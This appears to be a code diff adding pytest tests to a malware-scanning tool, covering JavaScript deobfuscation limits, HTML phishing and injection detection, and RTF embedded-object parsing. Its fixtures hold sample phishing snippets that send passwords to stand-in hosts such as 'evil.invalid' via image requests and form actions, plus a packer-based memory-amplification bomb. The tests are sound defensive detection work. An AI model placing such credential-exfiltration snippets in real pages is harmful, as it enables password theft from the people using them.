@@ -147,7 +147,6 @@ def test_rtf_benign_plain_stays_clean():
 def test_disk_image_executable_rule_fires_and_benign_stays_clean(tmp_path: Path, monkeypatch):
     """Spec 020 (Paket B): ISO containing an executable emits ARCH_DISK_IMAGE_EXECUTABLE (30)."""
     iso_bytes = b"\x00" * 0x8001 + b"CD001" + b"\x00" * 2048
-    pe_bytes = _minimal_pe_bytes()
 
     disp = _no_av_dispatcher()
     monkeypatch.setattr(
@@ -175,7 +174,6 @@ def test_disk_image_executable_rule_fires_and_benign_stays_clean(tmp_path: Path,
     res_benign = disp.scan_path(iso_path)
     assert "ARCH_DISK_IMAGE_EXECUTABLE" not in {i.rule_id for i in res_benign.all_indicators()}
     assert _find_disk_image_executables([ScanResult(path="sub/doc.pdf", detected_type="pdf")]) == []
-    assert pe_bytes[:2] == b"MZ"
 
 
 # === Package C: PE In-Memory PE_UNSIGNED + .NET ===
@@ -510,3 +508,197 @@ def test_pdf_benign_openaction_page_destination_array_not_flagged():
     ctx = AnalysisContext(path=Path("fit.pdf"), data=raw, size=len(raw), detected_type="pdf")
     ids = {i.rule_id for i in PdfPipeline().analyze(ctx)}
     assert "PDF_KW_OpenAction" not in ids
+
+
+def test_dean_edwards_memory_amplification_bomb_bounded():
+    """F-01: Dean Edwards bomb (50k tokens x 100 KiB symbol -> ~5 GB) aborts in O(max_output) RAM."""
+    import tracemalloc
+
+    from malaz.core.js_deobf import _decode_dean_edwards_packer
+
+    payload = "0 " * 50_000
+    big_sym = "A" * 100_000
+    bomb = f"eval(function(p,a,c,k,e,d){{return p}}('{payload}',10,1,'{big_sym}'.split('|')))"
+
+    tracemalloc.start()
+    try:
+        out, chg, lim = _decode_dean_edwards_packer(bomb, max_output=65_536)
+        _cur, peak = tracemalloc.get_traced_memory()
+    finally:
+        tracemalloc.stop()
+
+    assert chg is False
+    assert lim is True
+    assert out == bomb
+    # Strictly bounded well below gigabyte-scale amplification
+    assert peak < 5 * 1024 * 1024
+
+    res = deobfuscate_js_detailed(bomb, explicit_script=True)
+    assert res.limit_hit is True
+
+
+def test_dean_edwards_block_cap_sets_limit_hit():
+    """F-03: Exactly 8 Dean Edwards blocks stay clean; 9th block sets limit_hit=True."""
+    from malaz.core.js_deobf import _decode_dean_edwards_packer
+
+    block = "eval(function(p,a,c,k,e,d){return p}('0(1)',10,2,'eval|x'.split('|')));\n"
+    out8, chg8, lim8 = _decode_dean_edwards_packer(block * 8, max_output=65_536)
+    assert chg8 is True
+    assert lim8 is False
+    assert out8.count("eval(x)") == 8
+
+    out9, chg9, lim9 = _decode_dean_edwards_packer(block * 9, max_output=65_536)
+    assert chg9 is True
+    assert lim9 is True
+    assert out9.count("eval(x)") == 8
+
+    res9 = deobfuscate_js_detailed(block * 9, explicit_script=True)
+    assert res9.limit_hit is True
+
+
+def test_split_join_expansion_budget_stops_pre_cap():
+    """F-05: Expanding .split('#').join('XXXXXXXX') stops at max_output and preserves limit_hit."""
+    from malaz.core.js_deobf import _decode_split_join_literals
+
+    item = "'" + ("a#" * 200) + "'.split('#').join('XXXXXXXX');\n"
+    # Single expanding literal larger than max_output
+    out1, chg1, _hi1, lim1 = _decode_split_join_literals(item, max_output=512)
+    assert chg1 is False
+    assert lim1 is True
+    assert out1 == item
+
+    # First edit fits, second edit exceeds max_output -> partial edit applied, limit_hit preserved
+    two = "'a#b#c'.split('#').join('');\n" + item
+    out2, chg2, _hi2, lim2 = _decode_split_join_literals(two, max_output=512)
+    assert chg2 is True
+    assert lim2 is True
+    assert '"abc"' in out2
+    assert len(out2) <= 512
+
+
+def test_html_innerhtml_and_insertadjacenthtml_indirection():
+    """F-02: Variable indirection with .innerHTML= / .insertAdjacentHTML( fires HTML_OBFUSCATED_SCRIPT."""
+    pipe = WebContentPipeline()
+    b64 = base64.b64encode(b"<p>hello world obfuscated payload string here</p>").decode("ascii")
+
+    html_inner = (
+        f'<html><body><script>var p = atob("{b64}"); '
+        "document.body.innerHTML = p;</script></body></html>"
+    ).encode()
+    ctx1 = AnalysisContext(
+        path=Path("inner.html"), data=html_inner, size=len(html_inner), detected_type="html"
+    )
+    assert "HTML_OBFUSCATED_SCRIPT" in {i.rule_id for i in pipe.analyze(ctx1)}
+
+    html_adj = (
+        f'<html><body><script>var p = atob("{b64}"); '
+        f'el.insertAdjacentHTML("beforeend", p);</script></body></html>'
+    ).encode()
+    ctx2 = AnalysisContext(path=Path("adj.html"), data=html_adj, size=len(html_adj), detected_type="html")
+    assert "HTML_OBFUSCATED_SCRIPT" in {i.rule_id for i in pipe.analyze(ctx2)}
+
+    # Anti-FP: equality comparison (==) or dotted foo.eval() must not fire HTML_OBFUSCATED_SCRIPT
+    html_cmp = (
+        f'<html><body><script>var p = atob("{b64}"); '
+        f'if (el.innerHTML == "ok") {{ foo.eval(p); }}</script></body></html>'
+    ).encode()
+    ctx3 = AnalysisContext(path=Path("cmp.html"), data=html_cmp, size=len(html_cmp), detected_type="html")
+    assert "HTML_OBFUSCATED_SCRIPT" not in {i.rule_id for i in pipe.analyze(ctx3)}
+
+
+def test_html_inline_event_redirects_and_password_exfil_paths():
+    """F-04: Inline event-handler redirects, new password attributes, and new Image()/.action= exfil."""
+    pipe = WebContentPipeline()
+
+    # 1. Inline onload redirect -> HTML_EXTERNAL_REDIRECT (weight 20)
+    ev_redir = b'<html><body onload="location.href=\'https://phish-portal.invalid/login\'"></body></html>'
+    ctx_r = AnalysisContext(path=Path("r.html"), data=ev_redir, size=len(ev_redir), detected_type="html")
+    inds_r = {i.rule_id: i for i in pipe.analyze(ctx_r)}
+    assert "HTML_EXTERNAL_REDIRECT" in inds_r
+    assert inds_r["HTML_EXTERNAL_REDIRECT"].weight == 20
+
+    # 2. Localhost-subdomain bypass must still be caught
+    ev_sub = b'<html><body onload="location.href=\'https://localhost.evil.invalid/login\'"></body></html>'
+    ctx_sub = AnalysisContext(path=Path("sub.html"), data=ev_sub, size=len(ev_sub), detected_type="html")
+    assert "HTML_EXTERNAL_REDIRECT" in {i.rule_id for i in pipe.analyze(ctx_sub)}
+
+    # 3. Genuine localhost inline redirect stays clean
+    ev_loc = b'<html><body onload="location.href=\'http://localhost:8080/app\'"></body></html>'
+    ctx_loc = AnalysisContext(path=Path("loc.html"), data=ev_loc, size=len(ev_loc), detected_type="html")
+    assert "HTML_EXTERNAL_REDIRECT" not in {i.rule_id for i in pipe.analyze(ctx_loc)}
+
+    # 4. Long article (>= 200 visible chars) with button onclick redirect stays clean
+    article = (
+        b"<html><body><h1>Security Guide</h1><p>"
+        + b"Detailed offline documentation explaining safe archive inspection workflows. " * 4
+        + b'</p><button onclick="location.href=\'https://docs.example.org/next\'">Next</button>'
+        + b"</body></html>"
+    )
+    ctx_art = AnalysisContext(path=Path("art.html"), data=article, size=len(article), detected_type="html")
+    assert "HTML_EXTERNAL_REDIRECT" not in {i.rule_id for i in pipe.analyze(ctx_art)}
+
+    # 5. autocomplete="current-password" + new Image() exfil -> HTML_CREDENTIAL_FORM (25)
+    phish_img = (
+        b'<html><body><input type="text" autocomplete="current-password">'
+        b'<script>var img = new Image(); img.src = "https://evil.invalid/log?p=" + x;</script>'
+        b"</body></html>"
+    )
+    ctx_img = AnalysisContext(
+        path=Path("img.html"), data=phish_img, size=len(phish_img), detected_type="html"
+    )
+    inds_img = {i.rule_id: i for i in pipe.analyze(ctx_img)}
+    assert "HTML_CREDENTIAL_FORM" in inds_img
+    assert inds_img["HTML_CREDENTIAL_FORM"].weight == 25
+
+    # 6. name="passwd" + .action = external URL -> HTML_CREDENTIAL_FORM
+    phish_act = (
+        b'<html><body><form><input name="passwd"></form>'
+        b'<script>document.forms[0].action = "https://evil.invalid/steal";</script>'
+        b"</body></html>"
+    )
+    ctx_act = AnalysisContext(
+        path=Path("act.html"), data=phish_act, size=len(phish_act), detected_type="html"
+    )
+    assert "HTML_CREDENTIAL_FORM" in {i.rule_id for i in pipe.analyze(ctx_act)}
+
+    # 7. id="login-password" + external form action -> HTML_CREDENTIAL_FORM
+    phish_id = (
+        b'<html><body><form action="https://evil.invalid/post">'
+        b'<input id="login-password"></form></body></html>'
+    )
+    ctx_id = AnalysisContext(path=Path("id.html"), data=phish_id, size=len(phish_id), detected_type="html")
+    assert "HTML_CREDENTIAL_FORM" in {i.rule_id for i in pipe.analyze(ctx_id)}
+
+    # 8. Anti-FP: checkbox with id="show-password" or localhost-only exfil must stay clean
+    benign_cb = (
+        b'<html><body><form action="https://example.org/prefs">'
+        b'<input type="checkbox" id="show-password"></form></body></html>'
+    )
+    ctx_cb = AnalysisContext(path=Path("cb.html"), data=benign_cb, size=len(benign_cb), detected_type="html")
+    assert "HTML_CREDENTIAL_FORM" not in {i.rule_id for i in pipe.analyze(ctx_cb)}
+
+    benign_loc_pw = (
+        b'<html><body><input name="passwd">'
+        b'<script>var img = new Image(); img.src = "http://localhost/pixel.gif";</script>'
+        b"</body></html>"
+    )
+    ctx_lpw = AnalysisContext(
+        path=Path("lpw.html"), data=benign_loc_pw, size=len(benign_loc_pw), detected_type="html"
+    )
+    assert "HTML_CREDENTIAL_FORM" not in {i.rule_id for i in pipe.analyze(ctx_lpw)}
+
+
+def test_rtf_ignorable_group_with_nested_objdata_does_not_abort_stream():
+    r"""F-06: {\*\junk \objdata 00} inside a real \objdata stream is ignored, preserving payload."""
+    ole_payload = b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1" + b"\x00" * 64
+    hex_ole = ole_payload.hex().encode("ascii")
+    rtf = (
+        b"{\\rtf1{\\objdata "
+        + hex_ole[:16]
+        + b"{\\*\\junk \\objdata 00}"
+        + hex_ole[16:]
+        + b"}}"
+    )
+    objs = list(iter_rtf_objects(rtf))
+    assert len(objs) == 1
+    assert objs[0][1] == ole_payload
